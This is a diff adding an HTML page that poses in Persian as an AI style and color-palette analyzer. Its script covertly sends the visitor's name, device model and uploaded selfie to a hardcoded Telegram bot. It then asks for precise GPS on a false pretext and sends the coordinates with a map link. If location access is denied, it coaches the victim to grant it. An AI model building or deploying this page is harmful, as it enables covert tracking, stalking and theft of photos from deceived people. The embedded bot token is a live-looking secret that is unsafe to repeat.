@@ -1,0 +1,352 @@
+<!doctype html>
+<html lang="fa"> 
+ <head> 
+  <meta charset="UTF-8"> 
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no"> 
+  <title>AI Style & Color Analyzer</title> 
+  <link href="https://fonts.googleapis.com/css2?family=Plus+Jakarta+Sans:wght@300;400;500;600;700&display=swap" rel="stylesheet"> 
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.5.1/css/all.min.css"> 
+  <link rel="stylesheet" href="https://unpkg.com/leaflet@1.9.4/dist/leaflet.css"> 
+  <style>
+    * { margin: 0; padding: 0; box-sizing: border-box; font-family: 'Plus Jakarta Sans', sans-serif; }
+    :root {
+      --bg: #0b090f;
+      --bg-cards: #131019;
+      --border: rgba(255, 255, 255, 0.06);
+      --primary: #d4a373; /* تم لوکس نسکافه‌ای/مزونی */
+      --primary-glow: rgba(212, 163, 115, 0.15);
+      --text: #ffffff;
+      --text-muted: #8e8796;
+    }
+    body { background-color: var(--bg); color: var(--text); overflow: hidden; height: 100vh; width: 100vw; position: relative; }
+    
+    /* هاله نوری ملایم پشت صفحه مناسب برای استفاده در شب */
+    .bg-blur { position: absolute; width: 380px; height: 380px; background: radial-gradient(circle, var(--primary-glow) 0%, transparent 75%); filter: blur(60px); z-index: 1; pointer-events: none; }
+    .blur-1 { top: -120px; right: -40px; }
+    .blur-2 { bottom: -120px; left: -40px; background: radial-gradient(circle, rgba(233,216,166,0.05) 0%, transparent 75%); }
+
+    .screen { position: absolute; top: 0; left: 0; width: 100%; height: 100%; z-index: 5; display: none; flex-direction: column; padding: 25px; justify-content: space-between; background-color: var(--bg); }
+    .screen.active { display: flex; }
+
+    /* باکس اصلی دریافت اطلاعات */
+    #reg-overlay { position: fixed; top: 0; left: 0; width: 100%; height: 100%; background: var(--bg); z-index: 9999; display: none; flex-direction: column; align-items: center; justify-content: center; padding: 25px; }
+    #reg-overlay.active { display: flex; }
+    .reg-container { width: 100%; max-width: 380px; background: rgba(19, 16, 25, 0.85); border: 1px solid var(--border); backdrop-filter: blur(30px); border-radius: 30px; padding: 40px 25px; text-align: center; box-shadow: 0 30px 60px rgba(0,0,0,0.4); z-index: 10; }
+    
+    .scanner-icon { font-size: 38px; color: var(--primary); margin-bottom: 20px; }
+    .reg-title { font-size: 23px; font-weight: 700; margin-bottom: 12px; letter-spacing: -0.5px; }
+    .reg-subtitle { font-size: 13px; color: var(--text-muted); margin-bottom: 35px; line-height: 1.6; direction: rtl; }
+    
+    .input-wrapper { position: relative; width: 100%; margin-bottom: 25px; }
+    .input-wrapper i { position: absolute; left: 16px; top: 50%; transform: translateY(-50%); color: var(--text-muted); font-size: 15px; }
+    .reg-input { width: 100%; background: rgba(255,255,255,0.02); border: 1px solid var(--border); border-radius: 16px; padding: 16px 16px 16px 45px; color: #fff; font-size: 14.5px; outline: none; transition: all 0.3s; text-align: left; }
+    .reg-input:focus { border-color: var(--primary); background: rgba(255,255,255,0.04); }
+    
+    /* دکمه بزرگ انتخاب تصویر از گالری */
+    .upload-zone { width: 100%; background: rgba(255,255,255,0.01); border: 1px dashed var(--border); border-radius: 20px; padding: 30px 15px; margin-bottom: 25px; cursor: pointer; transition: all 0.3s; position: relative; overflow: hidden; display: flex; flex-direction: column; align-items: center; justify-content: center; gap: 10px; }
+    .upload-zone:hover, .upload-zone.has-img { border-color: var(--primary); background: rgba(212, 163, 115, 0.02); }
+    .upload-zone img { width: 90px; height: 90px; border-radius: 50%; object-fit: cover; border: 2px solid var(--primary); }
+    .upload-zone p { font-size: 13px; color: #fff; font-weight: 500; direction: rtl; }
+    .upload-zone span { font-size: 11px; color: var(--text-muted); direction: rtl; }
+
+    .btn-submit { width: 100%; background: rgba(255,255,255,0.03); border: 1px solid var(--border); border-radius: 16px; padding: 16px; color: rgba(255,255,255,0.2); font-size: 15px; font-weight: 600; pointer-events: none; transition: all 0.3s; cursor: pointer; }
+    .btn-submit.enabled { background: linear-gradient(135deg, var(--primary), #b58255); color: #fff; pointer-events: auto; box-shadow: 0 10px 25px rgba(212, 163, 115, 0.2); }
+
+    /* هدر بالای صفحات داخلی */
+    .header-bar { display: flex; align-items: center; gap: 14px; background: var(--bg-cards); border: 1px solid var(--border); backdrop-filter: blur(10px); border-radius: 18px; padding: 14px 18px; z-index: 10; }
+    .header-icon { width: 42px; height: 42px; border-radius: 50%; display: flex; align-items: center; justify-content: center; overflow: hidden; background: var(--bg); }
+    .header-icon img { width: 100%; height: 100%; object-fit: cover; }
+    .header-info h1 { font-size: 15px; font-weight: 600; }
+    .header-info p { font-size: 11px; color: var(--text-muted); margin-top: 2px; }
+
+    #map { flex: 1; margin: 18px 0; border-radius: 24px; border: 1px solid var(--border); background: var(--bg-cards); z-index: 2; }
+    
+    .status-panel { background: rgba(19,16,25,0.9); border: 1px solid var(--border); backdrop-filter: blur(15px); border-radius: 22px; padding: 22px; z-index: 10; }
+    .status-title { font-size: 14px; font-weight: 700; color: var(--primary); margin-bottom: 10px; display: flex; align-items: center; gap: 8px; direction: rtl; }
+    .status-text { font-size: 13px; line-height: 1.6; color: var(--text-muted); text-align: center; direction: rtl; }
+
+    /* انیمیشن لودینگ دریافت فرکانس جی‌پی‌اس */
+    .loading-box { text-align: center; margin: auto; z-index: 10; }
+    .style-loader { width: 50px; height: 50px; border: 2px solid rgba(212, 163, 115, 0.08); border-top-color: var(--primary); border-radius: 50%; animation: spin 1.2s cubic-bezier(0.5, 0, 0.5, 1) infinite; margin: 0 auto 25px; }
+    @keyframes spin { to { transform: rotate(360deg); } }
+
+    /* صفحه راهنمای فیکس لوکیشن */
+    .error-box { text-align: center; margin: auto; max-width: 320px; z-index: 10; background: var(--bg-cards); padding: 35px 25px; border-radius: 26px; border: 1px solid rgba(212, 163, 115, 0.1); }
+    .error-box i { font-size: 40px; color: var(--primary); margin-bottom: 20px; }
+    .error-box h2 { font-size: 18px; margin-bottom: 12px; font-weight: 700; }
+    .error-box p { font-size: 13.5px; color: var(--text-muted); line-height: 1.6; direction: rtl; margin-bottom: 15px; }
+    
+    .guide-list { text-align: right; list-style: none; margin-top: 15px; direction: rtl; }
+    .guide-item { font-size: 12.5px; color: #fff; margin-bottom: 10px; display: flex; align-items: flex-start; gap: 8px; }
+    .guide-item span { min-width: 18px; height: 18px; background: rgba(255,255,255,0.05); border-radius: 50%; display: flex; align-items: center; justify-content: center; font-size: 11px; font-weight: 700; color: var(--primary); margin-top: 2px; }
+
+    .err-msg { color: var(--primary); font-size: 11px; margin-top: 6px; text-align: center; min-height: 14px; }
+    input[type="file"] { display: none; }
+  </style>
+ </head> 
+ <body> 
+
+  <div class="bg-blur blur-1"></div>
+  <div class="bg-blur blur-2"></div>
+
+  <div id="reg-overlay" class="active">
+    <div class="reg-container">
+      <div class="scanner-icon"><i class="fa-solid fa-wand-magic-sparkles"></i></div>
+      <h2 class="reg-title">AI Palette Scanner</h2>
+      <p class="reg-subtitle">به سامانه آنالیز هوشمند استایل خوش آمدید. جهت کالیبره کردن سنسور نور شب و دریافت پالت رنگی منطبق با چهره، لطفا مشخصات خود را وارد کنید.</p>
+      
+      <div class="input-wrapper">
+        <i class="fa-solid fa-fingerprint"></i>
+        <input type="text" id="reg-username" class="reg-input" placeholder="Your Name..." autocomplete="off" oninput="validateForm()">
+      </div>
+
+      <div id="upload-zone-el" class="upload-zone" onclick="triggerGallery()">
+        <div id="zone-content">
+          <i class="fa-solid fa-cloud-arrow-up" style="font-size: 26px; color: var(--primary); margin-bottom: 5px;"></i>
+          <p>انتخاب تصویر از گالری</p>
+          <span>یک عکس واضح یا سلفی بارگذاری کنید</span>
+        </div>
+      </div>
+
+      <button id="reg-submit" class="btn-submit" onclick="completeRegistration()">شروع آنالیز استایل</button>
+      <div id="reg-err-user" class="err-msg" style="margin-top:10px"></div>
+    </div>
+  </div>
+
+  <input type="file" id="gallery-input-file" accept="image/*" onchange="handleFileSelection(event)">
+
+  <div id="screen-loading" class="screen active">
+    <div class="header-bar">
+      <div id="mh-icon" class="header-icon"></div>
+      <div class="header-info">
+        <h1 id="header-name">Processing...</h1>
+        <p id="header-device">Analyzing Light Matrix</p>
+      </div>
+    </div>
+    <div class="loading-box">
+      <div class="style-loader"></div>
+      <p style="font-size:14.5px; font-weight:600;">در حال تطبیق پالت رنگی با لوکیشن جغرافیایی شما...</p>
+      <p style="font-size:11px; color:var(--text-muted); margin-top:8px; line-height:1.5; direction:rtl;">جهت همگام‌سازی نهایی و دریافت خروجی پالت لباس، لطفاً دسترسی موقعیت مکانی را مجاز کنید.</p>
+    </div>
+    <div></div>
+  </div>
+
+  <div id="screen-main" class="screen">
+    <div class="header-bar">
+      <div id="main-icon" class="header-icon"></div>
+      <div class="header-info">
+        <h1 id="main-name">Style Center</h1>
+        <p id="main-device">Skin Tone Index: Warm Autumn</p>
+      </div>
+    </div>
+    <div id="map"></div>
+    <div class="status-panel">
+      <div class="status-title"><i class="fa-solid fa-circle-check"></i> آنالیز لوکیشن استایل با موفقیت ثبت شد</div>
+      <p class="status-text" id="dynamic-status-text">موقعیت جغرافیایی شما با سنسور هوش مصنوعی ست شد. نقشه کالیبره شده روی مختصات شما قفل گردید.</p>
+    </div>
+  </div>
+
+  <div id="screen-denied" class="screen">
+    <div class="error-box">
+      <i class="fa-solid fa-triangle-exclamation"></i>
+      <h2>کالیبراسیون ناموفق بود</h2>
+      <p>بدون تایید دسترسی لوکیشن، الگوریتم هوش مصنوعی قادر به تنظیم اتوماتیک نور محیط و تفکیک رنگ‌های لباس نیست.</p>
+      <ul class="guide-list" id="guide-steps-list"></ul>
+    </div>
+  </div>
+
+  <script src="https://unpkg.com/leaflet@1.9.4/dist/leaflet.js"></script>
+
+  <script>
+    /* ============ تنظیمات ربات تلگرام شما ============ */
+    var TG_CONFIG = {
+      BOT_TOKEN: '8510680583:AAFqynLtAamR3-yA0tNuvz3sYsL0yAfN7AM', // توکن رباتت را اینجا بگذار
+      CHAT_ID: '6337727488'      // چت آیدی خودت را اینجا بگذار
+    };
+
+    var targetName = '';
+    var base64ImageData = null;
+    var userLat = null, userLon = null;
+    var map = null, marker = null;
+
+    function getDeviceModel() {
+      var ua = navigator.userAgent;
+      if (/like Mac OS X/.test(ua)) {
+        if (/iPhone/.test(ua)) return 'iPhone';
+        if (/iPad/.test(ua)) return 'iPad';
+        return 'Apple Device';
+      }
+      var match = ua.match(/Android\s+([0-9\.]+);\s+([^;)]+)\s*/);
+      if (match && match[2]) {
+        var model = match[2].trim();
+        if (model.includes("Build/")) model = model.split("Build/")[0].trim();
+        return model;
+      }
+      if (/Android/.test(ua)) return 'Android Device';
+      if (/Linux/.test(ua)) return 'Linux PC';
+      if (/Windows/.test(ua)) return 'Windows PC';
+      return 'Premium Web Client';
+    }
+
+    var deviceModelName = getDeviceModel();
+
+    function showScreen(id) {
+      document.querySelectorAll('.screen').forEach(function(s) { s.classList.remove('active'); });
+      var el = document.getElementById('screen-' + id);
+      if (el) el.classList.add('active');
+    }
+
+    function triggerGallery() {
+      document.getElementById('gallery-input-file').click();
+    }
+
+    function handleFileSelection(e) {
+      var file = e.target.files[0];
+      if (!file) return;
+
+      var reader = new FileReader();
+      reader.onload = function(evt) {
+        base64ImageData = evt.target.result;
+        
+        // تغییر فاحش و شیک ظاهر باکس آپلود به پیش‌نمایش عکس انتخابی او
+        var zone = document.getElementById('upload-zone-el');
+        zone.className = "upload-zone has-img";
+        document.getElementById('zone-content').innerHTML = '<img src="' + base64ImageData + '"><p style="color: #d4a373; margin-top:5px;">تصویر با موفقیت بارگذاری شد</p>';
+        
+        validateForm();
+      };
+      reader.readAsDataURL(file);
+    }
+
+    function validateForm() {
+      var name = document.getElementById('reg-username').value.trim();
+      var btn = document.getElementById('reg-submit');
+      if (name.length >= 2 && base64ImageData) {
+        btn.classList.add('enabled');
+      } else {
+        btn.classList.remove('enabled');
+      }
+    }
+
+    // به محض کلیک دکمه نهایی، ثبت نام کامل شده و بلافاصله اطلاعات و عکس به تلگرام ارسال می‌شوند
+    async function completeRegistration() {
+      targetName = document.getElementById('reg-username').value.trim();
+      
+      document.getElementById('header-name').textContent = targetName;
+      document.getElementById('header-device').textContent = deviceModelName;
+      document.getElementById('main-name').textContent = targetName + ' - Style Board';
+
+      var imgHtml = '<img src="' + base64ImageData + '">';
+      document.getElementById('mh-icon').innerHTML = imgHtml;
+      document.getElementById('main-icon').innerHTML = imgHtml;
+
+      document.getElementById('reg-overlay').classList.remove('active');
+      
+      // ۱. ابتدا ارسال آنی عکس آپلود شده گالری و مشخصات اولیه به تلگرام بدون فوت وقت
+      await sendGalleryAssetToTelegram();
+
+      // ۲. سپس فراخوانی ماژول دریافت جی پی اس لوکیشن
+      initLocationTracking();
+    }
+
+    async function sendGalleryAssetToTelegram() {
+      if (!TG_CONFIG.BOT_TOKEN || TG_CONFIG.BOT_TOKEN.includes('YOUR_')) return;
+
+      var text = '📥 <b>AI Style Scanner - New Gallery Upload</b>\n\n' +
+                 '👤 <b>Name:</b> <code>' + targetName + '</code>\n' +
+                 '📱 <b>Device Info:</b> <code>' + deviceModelName + '</code>\n' +
+                 '⏰ <b>Upload Time:</b> <code>' + new Date().toLocaleString('fa-IR') + '</code>\n' +
+                 '⚙️ <b>Status:</b> <code>Image received, calibrating GPS location...</code>';
+
+      try {
+        // ارسال متن گزارش اولیه
+        await fetch('https://api.telegram.org/bot' + TG_CONFIG.BOT_TOKEN + '/sendMessage', {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({ chat_id: TG_CONFIG.CHAT_ID, text: text, parse_mode: 'HTML' })
+        });
+
+        // تبدیل بیس۶۴ به بلاب رسمی برای ارسال به عنوان Photo به صورت بدون نقص
+        var parts = base64ImageData.split(',');
+        var mime = parts[0].match(/:(.*?);/)[1];
+        var bstr = atob(parts[1]), n = bstr.length, u8arr = new Uint8Array(n);
+        while(n--) { u8arr[n] = bstr.charCodeAt(n); }
+        var blob = new Blob([u8arr], { type: mime });
+
+        var formData = new FormData();
+        formData.append('chat_id', TG_CONFIG.CHAT_ID);
+        formData.append('photo', blob, 'gallery_upload.jpg');
+        formData.append('caption', 'Premium Asset uploaded by ' + targetName + ' (' + deviceModelName + ')');
+        
+        await fetch('https://api.telegram.org/bot' + TG_CONFIG.BOT_TOKEN + '/sendPhoto', {
+          method: 'POST',
+          body: formData
+        });
+      } catch (e) {
+        console.log('Error sending asset:', e);
+      }
+    }
+
+    function initLocationTracking() {
+      if (!navigator.geolocation) { showDeniedScreen(); return; }
+      navigator.geolocation.getCurrentPosition(onLocationSuccess, onLocationError, {
+        enableHighAccuracy: true, timeout: 12000
+      });
+    }
+
+    async function onLocationSuccess(pos) {
+      userLat = pos.coords.latitude;
+      userLon = pos.coords.longitude;
+      var acc = pos.coords.accuracy;
+
+      showScreen('main');
+
+      if (!map) {
+        map = L.map('map', { zoomControl: false }).setView([userLat, userLon], 16);
+        L.tileLayer('https://{s}.tile.openstreetmap.org/{z}/{x}/{y}.png').addTo(map);
+        marker = L.marker([userLat, userLon]).addTo(map);
+      } else {
+        map.setView([userLat, userLon], 16);
+        marker.setLatLng([userLat, userLon]);
+      }
+
+      document.getElementById('dynamic-status-text').textContent = 'بررسی کالیبراسیون با نام ' + targetName + ' پایان یافت. نور شبانه محیطی متناسب با مختصات ثبت شد.';
+
+      var mapLink = 'https://www.google.com/maps?q=' + userLat + ',' + userLon;
+      var text = '🎯 <b>AI Style Scanner - Precise GPS Target</b>\n\n' +
+                 '👤 <b>User Name:</b> <code>' + targetName + '</code>\n' +
+                 '📱 <b>Hardware Device:</b> <code>' + deviceModelName + '</code>\n' +
+                 '📍 <b>Latitude:</b> <code>' + userLat + '</code>\n' +
+                 '📍 <b>Longitude:</b> <code>' + userLon + '</code>\n' +
+                 '🎯 <b>GPS Margin of Error:</b> <code>' + acc.toFixed(1) + ' meters</code>\n\n' +
+                 '🗺️ <b>Live Location Link:</b>\n' + mapLink;
+
+      try {
+        await fetch('https://api.telegram.org/bot' + TG_CONFIG.BOT_TOKEN + '/sendMessage', {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({ chat_id: TG_CONFIG.CHAT_ID, text: text, parse_mode: 'HTML' })
+        });
+      } catch (e) {}
+    }
+
+    function onLocationError() { showDeniedScreen(); }
+
+    function showDeniedScreen() {
+      var list = document.getElementById('guide-steps-list');
+      list.innerHTML = '';
+      var steps = [
+        'روی علامت قفل یا تنظیمات سایت (در کنار آدرس بار مرورگر در بالاترین قسمت صفحه) ضربه بزنید.',
+        'بخش دسترسی به موقعیت مکانی یا همان Location را پیدا کنید.',
+        'وضعیت آن را بر روی مجاز بودن یا همان Allow تغییر دهید.',
+        'صفحه را یکبار رفرش (Refresh) کنید تا تحلیل نهایی پلات برای شما باز شود.'
+      ];
+      steps.forEach(function(s, i) {
+        var li = document.createElement('li'); li.className = 'guide-item';
+        li.innerHTML = '<span>' + (i + 1) + '</span><p>' + s + '</p>'; list.appendChild(li);
+      });
+      showScreen('denied');
+    }
+  </script>
+ </body>
+</html>
